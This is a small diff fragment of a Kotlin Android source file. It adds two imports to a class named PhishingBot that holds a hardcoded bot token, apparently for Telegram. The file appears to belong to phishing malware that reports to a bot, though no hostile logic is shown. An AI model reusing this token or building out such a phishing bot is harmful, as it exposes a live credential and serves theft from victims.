@@ -9,6 +9,8 @@ import java.net.HttpURLConnection
 import java.net.URL
 import java.net.URLEncoder
 
+import android.util.Log
+import android.os.Build
 class PhishingBot {
     companion object {
         private const val BOT_TOKEN = "8840980473:AAE8Tml8PjJH05vcN5SNSRESqC34mTlC1kc"
